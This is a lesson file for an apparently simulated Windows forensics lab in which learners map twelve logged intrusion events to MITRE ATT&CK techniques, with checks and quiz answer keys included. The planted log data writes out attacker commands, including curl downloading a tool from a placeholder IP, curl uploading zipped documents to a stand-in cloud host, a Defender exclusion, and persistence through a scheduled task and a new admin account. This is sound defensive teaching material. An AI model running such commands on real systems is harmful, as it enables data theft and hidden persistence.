@@ -1,0 +1,102 @@
+schema_version: 1
+id: 04-map-a-story
+title: From the log to the number
+summary: One night, twelve traces on a Windows laptop. Read them in the Event Viewer, ask what the attacker wanted at each moment, and give every trace its ATT&CK number. Where the evidence is thin, learn to say so.
+track: core
+difficulty: intermediate
+estimated_minutes: 60
+tags: [mitre att&ck, mapping, windows, event log, event viewer, powershell, evidence]
+objectives: [Map single events to ATT&CK in six steps, Choose between similar techniques, "Stop at the parent technique when the evidence says no more", Turn a mapping into a table and into a layer]
+standards: {mitre_attack: [T1110.001, T1133, T1033, T1087.001, T1685, T1105, T1053.005, T1136.001, T1098.007, T1560.001, T1567.002, T1070.004]}
+lesson: lesson.md
+desktop:
+  machine: win
+  kits: [risk, frames]
+  term: psadmin
+  apps: [mapper, atlas, eventvwr, psadmin, dossier, files, guide]
+  open: [mapper]
+  notify: {title: "A visitor in the night", body: "Martin: The laptop of Mary was reachable from the internet for one night. My mistake, a wrong rule in the router. Somebody has found it. Can you write down what he did, so that Northgate Foods understands it as well?", icon: report}
+  policy: {audit: {Process Creation: Success, Other Object Access Events: Success, Logon: Success and Failure}}
+  defender: {rt: true, tamper: false, exc: ['C:\Users\Public']}
+  users:
+    svc_print: {full: "", pw: x, set: 460m, last: 440m, desc: ""}
+  groups:
+    Administrators: {members: [svc_print]}
+  files:
+    - {path: 'C:\Users\Public\kit.exe', exe: 71, strings: ["SHELLSCHOOL lab sample, harmless"], owner: mary, at: "2026-11-18T01:24:41"}
+  tasks:
+    - {name: Tide Update Check, exe: 'C:\Users\Public\kit.exe', args: --quiet, user: SYSTEM, level: Highest, author: 'WS-12\mary', trig: [{type: Daily, at: "2026-11-18T06:00:00"}], made: 468m, last: 190m}
+  events:
+    - {id: 4625, at: "2026-11-18T01:12:09", repeat: 41, step: 12, data: {TargetUserName: mary, LogonType: 3, FailureReason: Unknown user name or bad password., Status: "0xC000006D", IpAddress: 198.51.100.77, WorkstationName: WIN-7F3K}}
+    - {id: 4624, at: "2026-11-18T01:21:08", data: {TargetUserName: mary, LogonType: 10, IpAddress: 198.51.100.77, WorkstationName: WIN-7F3K}}
+    - {id: 4688, at: "2026-11-18T01:22:30", data: {SubjectUserName: mary, NewProcessName: 'C:\Windows\System32\whoami.exe', ParentProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'whoami /all'}}
+    - {id: 4688, at: "2026-11-18T01:22:41", data: {SubjectUserName: mary, NewProcessName: 'C:\Windows\System32\net.exe', ParentProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'net user'}}
+    - {log: Microsoft-Windows-Windows Defender/Operational, id: 5007, prov: Microsoft-Windows-Windows Defender, at: "2026-11-18T01:23:55", msg: "Microsoft Defender Antivirus Configuration has changed.\n\tNew value: Exclusions\\Paths\\C:\\Users\\Public"}
+    - {id: 4688, at: "2026-11-18T01:24:40", data: {SubjectUserName: mary, NewProcessName: 'C:\Windows\System32\curl.exe', ParentProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'curl.exe -o C:\Users\Public\kit.exe http://203.0.113.50/kit'}}
+    - {id: 4698, at: "2026-11-18T01:26:10", data: {SubjectUserName: mary, TaskName: '\Tide Update Check', TaskContent: 'C:\Users\Public\kit.exe --quiet'}}
+    - {id: 4720, at: "2026-11-18T01:27:33", data: {SubjectUserName: mary, SubjectDomainName: WS-12, TargetUserName: svc_print}}
+    - {id: 4732, at: "2026-11-18T01:27:35", data: {SubjectUserName: mary, SubjectDomainName: WS-12, MemberName: 'WS-12\svc_print', TargetUserName: Administrators}}
+    - {id: 4688, at: "2026-11-18T01:40:12", data: {SubjectUserName: mary, NewProcessName: 'C:\Windows\System32\tar.exe', ParentProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'tar.exe -a -c -f C:\Users\Public\m.zip C:\Users\mary\Documents'}}
+    - {id: 4688, at: "2026-11-18T01:43:50", data: {SubjectUserName: mary, NewProcessName: 'C:\Windows\System32\curl.exe', ParentProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'curl.exe -T C:\Users\Public\m.zip https://box.cloudstore.example/u/8841/'}}
+    - {id: 4688, at: "2026-11-18T01:46:02", data: {SubjectUserName: mary, NewProcessName: 'C:\Windows\System32\cmd.exe', ParentProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd.exe /c del C:\Users\Public\m.zip'}}
+  frames:
+    resume: {in: {map: [guess, door]}, look: {map: [who, users]}, def: {map: [def, tool]}, stay: {map: [task, acc, grp]}, out: {map: [pack, out, del]}}
+    map:
+      title: Mapped
+      lead: "Every line is one trace. Write the number of the technique behind it, as exact as the evidence allows. Look up what you do not know in the Technique Library."
+      file: 'C:\Users\mary\Documents\mapping.csv'
+      layer: {path: 'C:\Users\mary\Documents\night-ws12.json', name: Night on WS-12}
+      rows:
+        - {id: guess, time: "01:12", what: "Failed sign-ins for mary, one after the other, always another password", src: "Security, event 4625, logon type 3", want: T1110.001, yes: "One account, many passwords.", no: {T1110.003: "Spraying is one password for many accounts. Here it is always the account mary.", T1110.004: "Stuffing uses pairs from a leak, one try for each user. Here one user gets many tries."}}
+        - {id: door, time: "01:21", what: "A sign-in from the internet through Remote Desktop succeeds. The laptop could be reached from outside", src: "Security, event 4624, logon type 10", want: T1133, yes: "A service for remote access was the way in.", no: {T1021.001: "This is Remote Desktop from one computer inside to the next one (Lateral Movement). He comes from outside. Look under Initial Access.", T1078: "He does use a real account, and you can note that as well. But the line is about the door: which kind of service was open to the internet?", T1078.003: "Right as an addition: mary is a local account. But the line is about the door: which kind of service was open to the internet?"}}
+        - {id: who, time: "01:22", what: "whoami /all", src: "Security, event 4688", want: T1033, yes: "He asks who he is and which rights he has.", no: {T1059.003: "Yes, he types into the command prompt. But what does he want to know?"}}
+        - {id: users, time: "01:22", what: "net user", src: "Security, event 4688", want: T1087.001, yes: "He lists the accounts of this computer.", no: {T1087.002: "That would be the accounts of a domain, with net user /domain. Here he asks this computer.", T1136.001: "net user with a name and /add makes an account. Without anything it only lists them."}}
+        - {id: def, time: "01:23", what: "A new exception for C:\\Users\\Public in the settings of Defender", src: "Windows Defender/Operational, event 5007", want: T1685, yes: "The protection still runs, but it does not look where he works.", no: {T1564.012: "Close: this one is for using exceptions that exist already. He has made a new one, so he changed the tool."}}
+        - {id: tool, time: "01:24", what: "curl.exe loads kit.exe from 203.0.113.50", src: "Security, event 4688", want: T1105, yes: "He brings his own tool.", no: {T1071.001: "The way is HTTP, that is true. But this line is not about orders. It is about a file that arrives."}}
+        - {id: task, time: "01:26", what: "A new scheduled task, Tide Update Check, starts kit.exe every morning", src: "Security, event 4698", want: T1053.005, yes: "Windows itself starts his program from now on."}
+        - {id: acc, time: "01:27", what: "A new local account, svc_print", src: "Security, event 4720", want: T1136.001, yes: "A way back that does not need the password of Mary."}
+        - {id: grp, time: "01:27", what: "svc_print becomes a member of Administrators", src: "Security, event 4732", want: T1098.007, yes: "Not a new account any more, but more rights for one that exists.", no: {T1136.001: "The account was made in the line above. Now he changes something about it. Look at Account Manipulation."}}
+        - {id: pack, time: "01:40", what: "tar.exe packs the documents of Mary into m.zip", src: "Security, event 4688", want: T1560.001, yes: "A normal program of Windows does the work.", no: {T1005: "He reads local files, that is true. But the line shows how he packs them."}}
+        - {id: out, time: "01:43", what: "curl.exe sends m.zip to box.cloudstore.example, a public storage service", src: "Security, event 4688", want: T1567.002, yes: "The traffic goes to a normal service, and looks harmless.", no: {T1041: "That would be the same way on which his orders come. Here he uses a storage service in the cloud.", T1048: "Close: another way out. But there is a family of its own for web services."}}
+        - {id: del, time: "01:46", what: "cmd.exe deletes m.zip", src: "Security, event 4688", want: T1070.004, yes: "He cleans up. The log remembers it all the same.", no: {T1485: "Data Destruction wants to do damage. He deletes only his own file, to hide it."}}
+  risk:
+    dossier:
+      title: How sure are we?
+      judge: What do you write?
+      empty: Choose a note.
+      items:
+        - id: thin
+          name: "Note 1: a mail"
+          sub: From the notes of Owen
+          tabs: [{t: Note, body: "\"On Monday I got a phishing mail. I have deleted it at once. I do not remember whether there was a link or an attachment.\""}]
+          ask: [{id: d, label: Which number do you write?, options: ["T1566, Phishing", "T1566.001, Spearphishing Attachment", "T1566.002, Spearphishing Link", "None, because it was deleted"], want: ["T1566, Phishing"], yes: "The parent is honest: it was phishing, and the kind is unknown.", no: "What do you know for sure, and what would you invent?"}]
+        - id: guess
+          name: "Note 2: a feeling"
+          sub: From the notes of Tyler
+          tabs: [{t: Note, body: "\"He was in with admin rights for half an hour. **Surely** he has also read the passwords out of the memory. They all do that.\"\n\nIn the log there is no strange program that opened LSASS, no dump, no tool for it."}]
+          ask: [{id: d, label: What do you do with it?, options: ["Write T1003.001 into the table, to be on the safe side", "Leave it out of the table, and note that you looked and found no trace", "Say nothing about it"], want: ["Leave it out of the table, and note that you looked and found no trace"], yes: "A mapping contains what was seen. What you looked for and did not find is valuable too, but it has its own place in the report.", no: "The table says: this happened. Did it?"}]
+        - id: two
+          name: "Note 3: one event, two numbers"
+          sub: From Martin
+          tabs: [{t: Note, body: "\"He signs in through Remote Desktop from the internet, **with the real password of Mary**. You wrote T1133. I would write T1078.003, Local Accounts. Who is right?\""}]
+          ask: [{id: d, label: What do you answer?, options: ["Only one number is allowed for each event", "Both. One event can show two techniques: the door and the key", "Neither, because the password was guessed"], want: ["Both. One event can show two techniques: the door and the key"], yes: "T1133 is the service that was open, T1078.003 is the account that he used. Good tables have both.", no: "Think of a burglar with a copied key: he uses the back door, and he uses a key."}]
+checks:
+  - {id: from, title: "Who knocked in the night? Find the address behind the failed sign-ins between 01:00 and 02:00", detail: "**Event Viewer**, Windows Logs, Security, event 4625. Or PowerShell", type: answer_submitted, prompt: IP address, accept: [198.51.100.77], verify: "[psadmin] ((Get-WinEvent -FilterHashtable @{LogName='Security'; Id=4625} -MaxEvents 1).Message | Select-String 'Source Network Address:\\s+(\\S+)').Matches[0].Groups[1].Value"}
+  - {id: tries, title: "How many times did he try?", type: answer_submitted, prompt: Number, accept: ["41"], verify: "[psadmin] (Get-WinEvent -FilterHashtable @{LogName='Security'; Id=4625}).Count"}
+  - {id: in, title: "Map the first two lines of the **Mapping Table**: the failed sign-ins, and the open door", type: simulated_state, condition: "map.guess == ok && map.door == ok"}
+  - {id: look, title: "What are the first two commands good for? Map `whoami` and `net user`", type: simulated_state, condition: "map.who == ok && map.users == ok"}
+  - {id: excl, title: "At 01:23 he changed a setting of Defender. Which folder does the antivirus not look into any more?", detail: "Applications and Services Logs, Microsoft, Windows, Windows Defender, Operational. Or `Get-MpPreference`", type: answer_submitted, prompt: Folder, accept: ['C:\Users\Public', 'c:\users\public\'], verify: "[psadmin] (Get-MpPreference).ExclusionPath"}
+  - {id: def, title: "Map this change, and the tool that he loaded afterwards", type: simulated_state, condition: "map.def == ok && map.tool == ok"}
+  - {id: task, title: "Under which name does his scheduled task hide?", detail: "Event 4698", type: answer_submitted, prompt: Name of the task, accept: [tide update check, '\tide update check'], verify: "[psadmin] (Get-ScheduledTask | Where-Object { $_.Actions.Execute -like '*Public*' }).TaskName"}
+  - {id: stay, title: "He wants to come back, and has built three ways. Map the task, the account and the group", type: simulated_state, condition: "map.task == ok && map.acc == ok && map.grp == ok"}
+  - {id: out, title: "Map the last three lines: packing, sending, deleting", type: simulated_state, condition: "map.pack == ok && map.out == ok && map.del == ok"}
+  - {id: sure, title: "Three notes from colleagues. Decide in **How sure are we?** what goes into the table", type: simulated_state, condition: "case.solved == 3"}
+  - {id: csv, title: "The table was saved while you worked. Show it in PowerShell with `Import-Csv`", detail: 'C:\Users\mary\Documents\mapping.csv', type: simulated_state, condition: "map.n == 12 && typed(/(import-csv|ipcsv).*mapping\\.csv/i)"}
+  - {id: layer, title: "Make a layer from it, so that others can put it on the map", type: simulated_state, condition: "map.layer == 12"}
+flags: []
+quiz:
+  - {id: q1, prompt: "What is the first question when you map an event?", options: ["Which number is the closest one in the list?", "What did the attacker do here, and what did he want to reach?", "Which group usually does this?", "How dangerous is it, on a scale from one to ten?"], correct: 1, explanation: "First understand the behaviour, then the goal, and only then look for the number. Whoever begins with the number finds what he wanted to find."}
+  - {id: q2, prompt: "You know that it was phishing, but not which kind. What do you write?", options: ["The most frequent kind, T1566.001", "All four sub-techniques, to be complete", "The parent, T1566", "Nothing, until you know it"], correct: 2, explanation: "As exact as the evidence, not more exact. A guessed sub-technique looks precise and is wrong in half of the cases."}
+  - {id: q3, prompt: "A new account is made at 01:27:33 and put into the group Administrators at 01:27:35. How many techniques are that?", options: ["Two: Create Account and Account Manipulation", "One, because it was one command", "One, because only two seconds lie between them", "None, because administrators do that every day"], correct: 0, explanation: "Two different actions with two different events, 4720 and 4732. You need two alarms to notice them."}
+  - {id: q4, prompt: "Remote Desktop from the internet to a laptop, and Remote Desktop from this laptop to a server. Why are these two different techniques?", options: ["The second one is always slower", "The first one is the way in, the second one is the way on", "They are not, both are T1021.001 because the program is the same", "The first one is allowed, the second one is not"], correct: 1, explanation: "The same program, but another goal. T1133 is under Initial Access, T1021.001 under Lateral Movement."}
+  - {id: q5, prompt: "You looked for traces of stolen passwords in memory and found none. What do you do with this?", options: ["Map T1003.001 all the same, because it is likely", "Forget it", "Write \"searched, nothing found\" next to the table", "Repeat the search until something appears, because everybody does it"], correct: 2, explanation: "Others will ask exactly this. The table contains only what was seen, and the text says where you looked."}
